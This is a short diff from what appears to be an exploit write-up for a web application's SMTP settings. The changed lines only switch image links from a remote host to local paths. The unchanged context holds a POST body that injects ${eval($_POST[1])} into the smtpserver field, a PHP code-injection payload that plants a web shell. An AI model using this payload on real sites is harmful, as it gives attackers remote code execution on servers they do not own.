@@ -33,6 +33,6 @@ Priority: u=4
 smtpserver=${eval($_POST[1])}&smtpserverport=&smtpusermail=12345%40qq.com&smtpname=%E6%B5%B7%E6%B4%8B%E5%BD%B1%E8%A7%86%E7%BD%91&smtpuser=12345%40qq.com&smtppass=123456789&smtpreg=off&smtppsw=
 ```
 
-![QQ截图20240703085443-3](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407191152600.png)
+![QQ截图20240703085443-3](images/f8lub202407191152600.png)
 
-![](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407191152599.png)
+![](images/2J5Pi202407191152599.png)
